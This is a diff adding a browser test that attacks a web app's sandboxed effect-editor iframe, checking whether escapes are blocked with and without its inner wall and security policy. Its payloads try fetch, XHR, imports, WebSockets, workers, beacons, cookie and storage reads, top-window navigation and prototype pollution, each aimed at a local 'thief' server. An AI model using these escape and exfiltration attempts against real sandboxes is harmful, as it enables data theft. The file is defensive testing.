@@ -1,0 +1,123 @@
+/* Attacks the closed box of the effect editor (web/app/sandbox) in a real
+ * Chrome: node tests/sandbox-for-real.js. Code in the box tries everything it
+ * can think of to reach the page, the server or the internet. Once with the box
+ * as it is; and once without the inner wall, to see that the policy and the
+ * sandboxed frame are enough by themselves. At last without the policy, too:
+ * then the attacks have to succeed, or they are no good. Not part of npm test, which needs no browser.
+ */
+import assert from 'node:assert/strict';
+import { spawn } from 'node:child_process';
+import { createHash } from 'node:crypto';
+import fs from 'node:fs';
+import http from 'node:http';
+import os from 'node:os';
+import path from 'node:path';
+import { sleep, withChrome } from '../tools/chrome.js';
+
+const ROOT = path.join(import.meta.dirname, '..'), work = fs.mkdtempSync(path.join(os.tmpdir(), 'tree-sandbox-'));
+// Somebody waiting for loot: whatever reaches this server is a hole.
+const loot = [], thief = http.createServer((req, res) => { loot.push(req.url); res.writeHead(200, { 'Access-Control-Allow-Origin': '*', 'Content-Type': 'text/javascript' }); res.end('export default 1;'); });
+thief.on('upgrade', (req, socket) => { loot.push('upgrade ' + req.url); socket.destroy(); });
+await new Promise(r => thief.listen(0, '127.0.0.1', r));
+
+/** Each says what it got hold of, or throws, or never answers. `HOME` and `THIEF` are the two servers. */
+const ATTACKS = `
+  fetch_api: async () => (await fetch(HOME + 'api/show', { method: 'POST', mode: 'no-cors', body: '{"id":"sea"}' })).type,
+  fetch_relative: async () => (await fetch('/api/state')).status,
+  fetch_out: async () => (await fetch(THIEF + 'fetch', { mode: 'no-cors' })).type,
+  xhr: () => new Promise((done, no) => { const x = new XMLHttpRequest(); x.onload = () => done('loaded'); x.onerror = no; x.open('GET', THIEF + 'xhr'); x.send(); }),
+  import_scripts: () => { importScripts(THIEF + 'scripts'); return 'loaded'; },
+  import_module: async () => (await import(THIEF + 'module')).default,
+  import_home: async () => Object.keys(await import(HOME + 'app/storage.js')),
+  import_data: async () => (await import('data:text/javascript,export default 1')).default,
+  socket: () => new Promise((done, no) => { const s = new WebSocket(THIEF.replace('http', 'ws') + 'socket'); s.onopen = () => done('open'); s.onerror = no; }),
+  events: () => new Promise((done, no) => { const s = new EventSource(THIEF + 'events'); s.onopen = () => done('open'); s.onerror = no; }),
+  worker_out: () => new Promise((done, no) => { const w = new Worker(THIEF + 'worker'); w.onmessage = done; w.onerror = no; }),
+  worker_inside: () => new Promise((done, no) => { const w = new Worker(URL.createObjectURL(new Blob(['fetch("' + THIEF + 'nested",{mode:"no-cors"}).then(()=>postMessage("sent"),()=>postMessage(""))']))); w.onmessage = e => (e.data ? done(e.data) : no(new Error('refused'))); w.onerror = no; }),
+  beacon: () => { if (!navigator.sendBeacon(THIEF + 'beacon')) throw new Error('no'); return 'sent'; },
+  storage: () => localStorage.length,
+  database: () => new Promise((done, no) => { const r = indexedDB.open('x'); r.onsuccess = () => done('open'); r.onerror = no; }),
+  caches: async () => (await caches.open('x')) && 'open',
+  cookies: () => document.cookie,
+  parent_page: () => parent.document.title,
+  top_page: () => { top.location = THIEF + 'top'; return 'gone'; },
+  window_open: () => open(THIEF + 'window').closed,
+  broadcast: () => { new BroadcastChannel('magic-fairy-tree').postMessage('hello'); throw new Error('nobody hears it'); },
+  function_global: async () => (await Function('return this')().fetch(THIEF + 'function', { mode: 'no-cors' })).type,
+  prototype_fetch: async () => (await Object.getPrototypeOf(Object.getPrototypeOf(globalThis)).fetch.call(globalThis, THIEF + 'prototype', { mode: 'no-cors' })).type,
+`;
+const attacker = `import { geo } from 'magic-fairy-tree';
+const HOME = '@HOME', THIEF = '@THIEF', got = {};
+const attacks = {${ATTACKS}};
+for (const [name, attack] of Object.entries(attacks)) {
+  const nothing = typeof setTimeout === 'function' ? new Promise(r => setTimeout(r, 150)) : new Promise(r => { let n = 0; (function wait() { if (++n > 3000) r(); else Promise.resolve().then(wait); })(); });
+  try { const loot = await Promise.race([Promise.resolve().then(attack), nothing]); if (loot !== undefined) got[name] = String(loot); } catch (e) { /* good */ }
+}
+export default { title: 'got ' + Object.entries(got).map(x => x.join(' ')).join(', '), colors: (t, p) => geo(p).map(() => [9, 0, 0]) };`;
+
+/** Code whose messages are no pictures, and what has to come of it. */
+const LIARS = {
+  'answers before it is asked': [`const post = globalThis.postMessage; post?.({ frames: new ArrayBuffer(2400), ms: 1 }); post?.({ told: '{}' }); post?.({ told: '{}' });`, true],
+  'other numbers than bytes': [`Uint8Array = class { constructor(n) { return new Float64Array(n); } };`, false],
+  'a list that grows': [`Array.prototype.push = function () { return 0; }; JSON.stringify = () => '{"isObject":true,"colors":"function","defaults":{"__proto__":{"polluted":1},"a":1}}';`, false],
+};
+
+async function attack(root, name, { open: isOpen = false } = {}) {
+  const server = spawn(process.execPath, [path.join(root, 'server.js'), '--no-players', '--port', '0', '--data', path.join(work, 'data-' + name)]);
+  try {
+    let said = '';
+    server.stdout.on('data', d => { said += d; });
+    while (!/localhost:\d+/.test(said)) await sleep(100);
+    const home = `http://localhost:${/localhost:(\d+)/.exec(said)[1]}/`, before = (await (await fetch(home + 'api/state')).json()).show.id;
+    process.env.TREE_URL = home;
+    await withChrome(async open => {
+      const page = await open('', { width: 900, height: 700 });
+      await page.wait('document.body?.classList.contains("ready")');
+      await page.run(`(async () => { window.B = await import('./app/sandbox/box.js'); window.L = (await import('./trees/living_room.js')).default; document.cookie = 'secret=1'; localStorage.setItem('secret', '1');
+        window.heard = []; addEventListener('message', e => heard.push(e.data));
+        window.go = async (code, patience) => { const box = B.openBox(code, L, { leds: [200, 200], ...(patience && { patience }) }); try { const made = await box.ready, { frames } = await box.frames(0, 2, {}); return { made, sum: frames.reduce((a, v) => a + v, 0), length: frames.length }; } catch (e) { return { problem: e.problem ?? String(e.stack) }; } finally { box.close(); } }; return 1; })()`);
+      const run = code => page.run(`go(${JSON.stringify(code)}, { library: 80, code: 40, frames: 10 })`);
+      const answer = await run(attacker.replace('@HOME', home).replace('@THIEF', `http://127.0.0.1:${thief.address().port}/`));
+      console.log(`${name}: ${answer.made?.titles.en ?? JSON.stringify(answer)}`);
+      await sleep(1500);
+      if (isOpen) { console.log(`${name}: ${loot.join(' ')}`); return assert.ok(loot.length > 3, 'the attacks do not work, so they show nothing'); }
+      assert.equal(answer.made?.titles.en, 'got', 'the box has a hole');
+      assert.deepEqual(loot, [], 'something got out');
+      const now = (await (await fetch(home + 'api/state')).json()).show.id;
+      assert.equal(now, before, 'the server was told something');
+      for (const [what, [first, stopped]] of Object.entries(LIARS)) {
+        const lied = await run(`import { geo } from 'magic-fairy-tree';\n${first}\nexport default { colors: (t, p) => geo(p).map(() => [9, 0, 0]) };`);
+        console.log(`${name}: ${what}: ${JSON.stringify(lied)}`);
+        assert.ok(lied.problem || lied.length === 2400, what);
+        if (stopped && name === 'without the inner wall') assert.equal(lied.problem?.reason, 'rules', what);
+      }
+      for (const [what, code] of Object.entries({ loop: 'for (;;);', memory: 'const all = []; for (;;) all.push(new Array(1e4).fill(0.5));', messages: 'for (;;) globalThis.postMessage?.({ told: "x" });' })) {
+        // A flood of messages can only hang the tab. The inner wall is what keeps that from happening, so there is nothing to try without it.
+        if (what === 'messages' && name === 'without the inner wall') continue;
+        const began = Date.now(), end = await page.run(`go(${JSON.stringify(`import { geo } from 'magic-fairy-tree';\nexport default { colors(t, p) { ${code} } };`)})`);
+        console.log(`${name}: ${what}: ${JSON.stringify(end.problem)} after ${Date.now() - began} ms`);
+        assert.ok(end.problem, what);
+      }
+      assert.deepEqual(await page.run('[heard.length, ({}).polluted ?? null, location.href, document.querySelectorAll("iframe").length]'), [0, null, home, 0], 'the page is as it was');
+      // The file by itself, in a tab of its own, is no part of the website either.
+      const alone = await open('app/sandbox/frame.html');
+      await sleep(500);
+      assert.equal(await alone.run('origin'), 'null');
+    });
+  } finally { server.kill(); await sleep(500); }
+}
+
+try {
+  await attack(ROOT, 'as it is');
+  // The same program without the loop that takes everything away from the worker.
+  const copy = path.join(work, 'copy');
+  for (const part of ['package.json', 'server.js', 'drivers', 'player', 'scan', 'server', 'web']) fs.cpSync(path.join(ROOT, part), path.join(copy, part), { recursive: true, filter: from => !/[\\/]clips$/.test(from) });
+  const file = path.join(copy, 'web', 'app', 'sandbox', 'frame.html'), html = fs.readFileSync(file, 'utf8'), open = html.replace('if (LANGUAGE.includes(key)) continue;', 'continue;');
+  assert.notEqual(open, html);
+  const [, script] = /<script>([^]*)<\/script>/.exec(open);
+  fs.writeFileSync(file, open.replace(/sha256-[^']*/, 'sha256-' + createHash('sha256').update(script).digest('base64')));
+  await attack(copy, 'without the inner wall');
+  console.log('nothing got out');
+  fs.writeFileSync(file, open.replace(/content="default-src[^"]*"/, 'content="default-src * blob: data: \'unsafe-inline\' \'unsafe-eval\'"'));
+  await attack(copy, 'without the policy', { open: true });
+} finally { thief.close(); fs.rmSync(work, { recursive: true, force: true, maxRetries: 5, retryDelay: 200 }); }
